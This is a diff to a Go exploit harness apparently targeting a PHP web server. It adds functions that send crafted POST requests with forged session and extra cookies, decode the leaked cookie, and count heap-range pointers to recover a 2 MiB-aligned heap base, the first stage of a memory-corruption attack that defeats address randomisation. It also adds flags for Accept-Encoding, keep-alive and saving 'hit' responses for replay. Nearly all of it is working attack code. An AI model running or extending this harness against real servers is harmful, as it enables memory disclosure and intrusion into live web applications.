@@ -62,12 +62,15 @@ type config struct {
 	sidPos   int
 	namePad  int
 	forgeName bool
+	ka         bool
 	aProgPos int
 	ncookies int
 	cookielen int
 	gCount   int
 	gLen     int
 	query    string
+	ace      string
+	dumpDir  string
 	stage    int
 	s2n      int
 	s2t      int
@@ -300,6 +303,9 @@ func sendReq(c config, conn net.Conn, rw *bufio.ReadWriter, body, boundary, cook
 	}
 	req := "POST " + c.path + c.query + " HTTP/1.1\r\nHost: " +
 		net.JoinHostPort(c.host, fmt.Sprint(c.port)) + "\r\n"
+	if c.ace != "" {
+		req += "Accept-Encoding: " + c.ace + "\r\n"
+	}
 	if cookie != "" {
 		req += "Cookie: " + cookie + "\r\n"
 	}
@@ -354,6 +360,9 @@ func post(c config, body, boundary, cookie string) (string, error) {
 	_ = conn.SetDeadline(time.Now().Add(c.timeout))
 	req := "POST " + c.path + c.query + " HTTP/1.1\r\nHost: " +
 		net.JoinHostPort(c.host, fmt.Sprint(c.port)) + "\r\n"
+	if c.ace != "" {
+		req += "Accept-Encoding: " + c.ace + "\r\n"
+	}
 	if cookie != "" {
 		req += "Cookie: " + cookie + "\r\n"
 	}
@@ -381,6 +390,92 @@ func cookie(resp string) string {
 		return rest[:j]
 	}
 	return rest
+}
+
+// decodeCookie mirrors the PoC's parse_cookie: only %XX escapes are decoded.
+func decodeCookie(s string) string {
+	var b strings.Builder
+	for i := 0; i < len(s); i++ {
+		if s[i] == '%' && i+2 < len(s) {
+			hi, ok1 := unhex(s[i+1])
+			lo, ok2 := unhex(s[i+2])
+			if ok1 && ok2 {
+				b.WriteByte(hi<<4 | lo)
+				i += 2
+				continue
+			}
+		}
+		b.WriteByte(s[i])
+	}
+	return b.String()
+}
+
+func unhex(c byte) (byte, bool) {
+	switch {
+	case c >= '0' && c <= '9':
+		return c - '0', true
+	case c >= 'a' && c <= 'f':
+		return c - 'a' + 10, true
+	case c >= 'A' && c <= 'F':
+		return c - 'A' + 10, true
+	}
+	return 0, false
+}
+
+// analyzeCookie applies the PoC's stage-1 acceptance test
+// (chunk_base_from_cookie): the decoded cookie must be long and hold at least 8
+// little-endian words in the heap range sharing one 2 MiB-aligned mode.
+func analyzeCookie(cj string) (decoded string, ptrs int, mode uint64) {
+	decoded = decodeCookie(cj)
+	if len(decoded) < 1000 {
+		return
+	}
+	modes := map[uint64]int{}
+	for i := 0; i+8 <= len(decoded); i += 8 {
+		v := binary.LittleEndian.Uint64([]byte(decoded[i:]))
+		if v >= 0x7F0000000000 && v < 0x800000000000 {
+			modes[v>>21]++
+		}
+	}
+	for m, n := range modes {
+		if n > ptrs {
+			ptrs, mode = n, m
+		}
+	}
+	return
+}
+
+// hitPath encodes this run's knobs in the filename so a hit found by a long
+// sweep can be replayed exactly.
+func hitPath(c config, tag string) string {
+	return fmt.Sprintf("%s/hit-%s-n%d-hm%d-sl%d-fl%d-fs%d-fo%d-fp%d-fn%d-ac%d-bc%d-gc%d-ka%d-%d.resp",
+		c.dumpDir, tag, c.stage1N, c.hugeMB, len(c.sid), c.forgeLen,
+		c.forgeLen79, c.forgeOff, c.forgepos, b2i(c.forgeName), c.acount,
+		c.bcount, c.gCount, b2i(c.ka), time.Now().UnixNano())
+}
+
+func b2i(b bool) int {
+	if b {
+		return 1
+	}
+	return 0
+}
+
+// saveHit persists a promising response so its bytes can be analysed offline.
+func saveHit(c config, resp, tag string) {
+	if c.dumpDir == "" {
+		return
+	}
+	if err := os.MkdirAll(c.dumpDir, 0o755); err != nil {
+		fmt.Printf("mkdir %s: %v\n", c.dumpDir, err)
+		return
+	}
+	path := hitPath(c, tag)
+	if err := os.WriteFile(path, []byte(resp), 0o644); err != nil {
+		fmt.Printf("save %s: %v\n", path, err)
+		return
+	}
+	fmt.Printf("saved %s\n", path)
 }
 
 // extraCookies builds the trailing cookies on B. Each extra cookie is its own
@@ -429,6 +524,8 @@ func main() {
 	verbose := flag.Bool("v", false, "print the leaked cookie")
 	flag.BoolVar(&c.hex, "hex", false, "print the cookie bytes as hex")
 	flag.StringVar(&c.dumpA, "dumpA", "", "write the last A response here")
+	flag.StringVar(&c.dumpDir, "dumpdir", "", "on a long cookie, save the B response here with the knobs in the filename")
+	flag.StringVar(&c.ace, "ace", "", "Accept-Encoding header on both requests (identity, gzip, ...)")
 	flag.IntVar(&c.ncookies, "ncookies", 0, "extra cookies to send alongside PHPSESSID on B")
 	flag.IntVar(&c.cookielen, "cookielen", 10, "length of each extra cookie value on B")
 	flag.IntVar(&c.gCount, "gcount", 0, "GET fields to send on B (parsed before POST)")
@@ -463,6 +560,7 @@ func main() {
 	ka := flag.Bool("ka", false, "send A and B on one connection (same worker behind round-robin)")
 	flag.Parse()
 	c.verbose = *verbose
+	c.ka = *ka
 	if *emit != "" {
 		_ = os.WriteFile(*emit+".A", []byte(buildA(c)), 0o644)
 		_ = os.WriteFile(*emit+".B", []byte(buildB(c)), 0o644)
@@ -506,14 +604,19 @@ func main() {
 			}
 			cj := cookie(resp)
 			status := strings.SplitN(resp, "\r\n", 2)[0]
-			fmt.Printf("attempt %d ka/b%d: %s bytes=%d cookie=%d decoded=%d\n",
-				attempt, idx, status, len(resp), len(cj), len(strings.ReplaceAll(cj, "%", "")))
+			dec, ptrs, mode := analyzeCookie(cj)
+			fmt.Printf("attempt %d ka/b%d: %s bytes=%d cookie=%d decoded=%d ptrs=%d\n",
+				attempt, idx, status, len(resp), len(cj), len(dec), ptrs)
 			if len(cj) != 32 && len(cj) != len(c.sid) && cj != "" {
+				saveHit(c, resp, "ka")
 				if c.verbose {
 					fmt.Printf("cookie: %s\n", cj)
 				}
-				fmt.Println("LEAK")
-				return
+				if ptrs >= 8 {
+					fmt.Printf("LEAK mode=0x%x\n", mode<<21)
+					return
+				}
+				fmt.Println("LONG")
 			}
 			continue
 		}
